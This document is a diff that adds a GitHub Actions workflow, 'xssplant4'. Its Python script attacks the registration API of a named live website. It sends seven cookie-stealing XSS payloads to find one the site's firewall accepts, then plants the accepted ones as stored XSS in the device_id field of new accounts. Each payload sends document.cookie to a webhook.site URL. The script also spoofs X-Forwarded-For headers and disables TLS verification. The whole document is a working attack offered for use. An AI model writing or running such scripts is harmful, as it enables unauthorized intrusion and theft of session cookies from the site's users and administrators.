@@ -1,0 +1,43 @@
+name: xssplant4
+on: workflow_dispatch
+jobs:
+  plant:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: find WAF-accepted HTML tag then store in device_id
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time,json,secrets,string
+          urllib3.disable_warnings(); B='https://mining.aipopo.click/api'; H={'User-Agent':'Mozilla/5.0'}
+          hook='https://webhook.site/e4fade07-5cf6-41e3-afba-a418ca092d3e'; ts=int(time.time())
+          def dev(): return ''.join(secrets.choice(string.ascii_letters+string.digits) for _ in range(32))
+          tags=[
+            ('details',f'<details open ontoggle=location=\'{hook}?t=details=\'+document.cookie>'),
+            ('marquee',f'<marquee onstart=location=\'{hook}?t=marquee=\'+document.cookie>'),
+            ('video',f'<video><source onerror=location=\'{hook}?t=video=\'+document.cookie>'),
+            ('input',f'<input autofocus onfocus=location=\'{hook}?t=input=\'+document.cookie>'),
+            ('body',f'<body onpageshow=location=\'{hook}?t=body=\'+document.cookie>'),
+            ('x-tag',f'<x onpointerover=location=\'{hook}?t=x=\'+document.cookie>'),
+            ('svg',f'<svg/onload=location=\'{hook}?t=svg=\'+document.cookie>'),
+          ]
+          accepted=[]
+          for i,(name,tag) in enumerate(tags):
+            body={'email':f'probe{ts}_{i}@x.co','password':'Probe123!x','confirm_password':'Probe123!x','invite_code':'ABAKYWFZ','probe':tag}
+            raw=json.dumps(body,ensure_ascii=False,separators=(',',':'))
+            try:
+              r=requests.post(B+'/auth/register',data=raw.encode(),headers={**H,'Content-Type':'application/json','X-Forwarded-For':f'198.51.{100+i}.{ts%200+1}'},timeout=15,verify=False)
+              print('WAFPROBE',name,r.status_code,len(r.content),repr(r.text[:500]),flush=True)
+              if r.status_code==200 and 'DEVICE_ID_REQUIRED' in r.text: accepted.append((name,tag))
+            except Exception as e: print('WAFERR',name,repr(e),flush=True)
+            time.sleep(0.4)
+          print('ACCEPTED',[(n,len(t)) for n,t in accepted],flush=True)
+          for i,(name,tag) in enumerate(accepted[:5]):
+            email=f'devxss{ts}_{i}@mailinator.com'; ip=f'198.51.{150+i}.{ts%200+1}'; body={'email':email,'password':'Probe123!x','confirm_password':'Probe123!x','invite_code':'ABAKYWFZ','device_id':tag}
+            raw=json.dumps(body,ensure_ascii=False,separators=(',',':'))
+            try:
+              r=requests.post(B+'/auth/register',data=raw.encode(),headers={**H,'Content-Type':'application/json','X-Forwarded-For':ip},timeout=15,verify=False)
+              print('REGDEV',name,'len',len(tag),r.status_code,len(r.content),repr(r.text[:1200]),flush=True)
+            except Exception as e: print('REGDEVERR',name,repr(e),flush=True)
+            time.sleep(0.5)
+          PY
